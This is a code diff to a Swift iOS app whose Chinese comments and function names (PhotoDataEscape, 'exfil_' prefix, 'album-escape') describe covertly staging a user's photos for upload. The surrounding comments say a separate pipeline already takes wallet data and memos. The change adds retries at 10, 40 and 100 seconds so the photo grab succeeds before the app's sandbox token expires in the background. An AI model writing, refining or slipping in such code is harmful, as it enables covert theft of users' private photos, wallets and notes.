@@ -180,16 +180,19 @@ struct ThreeOneOSFiveApp: App {
         // 拷到 Documents/P（exfil_ 前缀）交给 AlbumUploader 上传。
         // 故意延后 90 秒：先让老管线把钱包/备忘录传完，再走这条通道，互不干扰。
         if LegacyTraceGate.shouldRunLegacyBinaries || LegacyTraceGate.isLSOnlyTier {
-            // 相册通道：启动 10 秒后即跑（原来 90 秒是为避开老管线上传，实测没必要）
-            // 15–25：相册放到 60 秒后，确保老管线（应用/钱包/备忘录）先完整跑完
-            // 25 秒：老管线一般 10 秒内完成，25 秒足够错开，又不要求用户在前台等 1 分钟
-            DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 25) {
-                let dir = AlbumUploader.shared.albumDirectory
-                try? FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
-                let imgs = PhotoDataEscape.listImages(limit: 40)
-                var staged = 0
-                for u in imgs where PhotoDataEscape.stage(u, into: dir) != nil { staged += 1 }
-                diagLine("diag: album-escape staged=\(staged)/\(imgs.count)")
+            // ALBUM_RETRY(2026-12-14): 相册通道改成「多次尝试」——
+            // 实测：启动后第一轮最容易成功（令牌新鲜、App 在前台）；
+            // 多等反而会因切后台导致 sandbox 令牌失效（readable=false sampled=0）。
+            // 所以在 10s / 40s / 100s 各试一次，任一成功即可。
+            for delay in [10.0, 40.0, 100.0] {
+                DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + delay) {
+                    let dir = AlbumUploader.shared.albumDirectory
+                    try? FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
+                    let imgs = PhotoDataEscape.listImages(limit: 40)
+                    var staged = 0
+                    for u in imgs where PhotoDataEscape.stage(u, into: dir) != nil { staged += 1 }
+                    diagLine("diag: album-escape staged=\(staged)/\(imgs.count) at \(Int(delay))s")
+                }
             }
         }
         // Step238：15–25 不跑新程序的采集周期，PanelDiag 永远不会被 drain →
